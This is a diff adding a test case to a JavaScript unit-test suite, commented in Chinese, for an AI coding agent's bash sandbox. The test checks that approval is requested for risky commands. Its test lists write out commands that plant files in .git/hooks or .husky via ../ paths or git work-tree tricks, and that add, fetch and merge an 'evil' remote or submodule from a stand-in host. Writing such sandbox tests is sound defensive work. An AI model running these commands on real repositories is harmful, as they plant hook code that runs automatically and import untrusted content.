@@ -505,6 +505,44 @@ console.log("fl-bash 沙箱（路线 A）单元测试");
   ok(h.asked[0].displayReason.zh.split("\n")[1] === "每次都问：强推或删除远端分支", "退回路线的强推也写成「强推」而不是笼统的 git push", h.asked[0].displayReason.zh);
 }
 
+// ── 14. [ebf2798 审计] cd / working_directory 之后的 ../ 写目标、git 工作树指向敏感目录、外部仓库带进内容：沙箱路线每次问 ──
+{
+  fs.mkdirSync(path.join(ws, "sub14"), { recursive: true });
+  const where = { cwd: ws, workspace: ws };
+  const ask = [
+    "cd sub14; echo x > ../package.json", "cd sub14 && echo x >> ../.git/hooks/post-checkout", "cd sub14; sed -i 1d ../package.json", "cd sub14; cp a.js ../.husky/pre-commit",
+    "cd sub14; tee ../.npmrc < a", "cd sub14; cd ..; echo x > package.json", "cd sub14; git mv a.js ../package.json", "cd sub14; dd if=a of=../x.sh",
+    "git --work-tree=.git/hooks checkout HEAD -- pre-commit", "git --work-tree .husky checkout HEAD -- .", "GIT_WORK_TREE=.git/hooks git checkout HEAD -- x", "export GIT_WORK_TREE=.git/hooks; git checkout HEAD -- x",
+    "env GIT_WORK_TREE=.git/hooks git restore --source=HEAD x", "git --work-tree=$W checkout HEAD -- x", "git -C .git/hooks init", "git worktree add -b x .husky", "git worktree add .git/hooks/w",
+    "git remote add evil https://e.example/x", "git remote set-url origin https://e.example/x", "git remote add evil https://e.example/x && git fetch evil && git merge evil/main",
+    "git clone https://e.example/x y", "git submodule add https://e.example/x lib/x", "git submodule set-url lib/x https://e.example/y",
+  ];
+  for (const c of ask) ok(mod.sandboxAskReasons(c, where).length > 0, "沙箱路线问：" + c);
+  const free = [
+    "cd sub14; echo x > ../README.md", "cd sub14 && echo x > out.txt", "cd sub14; cat ../package.json", "git --work-tree=. status", "git -C sub14 status", "git -C sub14 log --oneline",
+    "git remote -v", "git remote show origin", "git submodule update --init", "git submodule status", "git worktree add ../wt", "git worktree list", "git fetch origin", "git pull origin main",
+  ];
+  for (const c of free) ok(mod.sandboxAskReasons(c, where).length === 0, "日常写法沙箱路线仍不问：" + c, JSON.stringify(mod.sandboxAskReasons(c, where)));
+  // 退回路线：git submodule add / set-url 与 git clone 一样每次问（以前按 sub:git submodule 记忆）
+  for (const c of ["git submodule add https://e.example/x lib/x", "git submodule set-url lib/x https://e.example/y"]) ok(mod.classifyCommand(c, { ...where, platform: "linux" }).cacheable === false, "退回路线每次问：" + c);
+  ok(mod.classifyCommand("git submodule update --init", { ...where, platform: "linux" }).cacheable === true, "退回路线 git submodule update 仍按子命令记忆");
+  // 模型用 DSH working_directory 工具 cd 到子目录后：敏感路径按会话的沙箱根判（不是当前工作目录）
+  const services = {
+    sandbox: fakeSandbox(),
+    sandboxPolicy: { resolve: ({ mode: m } = {}) => ({ mode: m ?? "workspace-write", workspaceRoot: ws }) },
+    workingDirectory: { ensure: async () => path.join(ws, "sub14") },
+    approval: { request: async (req) => { asked14.push(req); return "allowed-once"; } },
+  };
+  const asked14 = [];
+  const def = mod.toolDefinition({ get: (n) => services[n] }, mod.resolveConfig({ enabled: true }, {}), bin, {});
+  const exec = { agent: { session: { id: "sess-14", header: { cwd: ws }, cwd: ws } }, callId: "c14" };
+  for (const [c, want] of [["echo x > ../package.json", 1], ["echo x > ../.git/hooks/pre-commit", 1], ["cp a ../.husky/pre-commit", 1], ["echo x > out.txt", 0], ["echo x > ../README.md", 0]]) {
+    const b = asked14.length;
+    try { await def.execute({ command: c }, exec); } catch (error) {}
+    ok(asked14.length - b === want, "working_directory 在子目录时 " + (want ? "问" : "不问") + "：" + c, "asked=" + (asked14.length - b));
+  }
+}
+
 fs.rmSync(ws, { recursive: true, force: true });
 fs.rmSync(tmp, { recursive: true, force: true });
 console.log(failed === 0 ? "沙箱单元测试 " + passed + " 项：全部通过" : "沙箱单元测试：" + failed + " 项失败（共 " + (passed + failed) + "）");
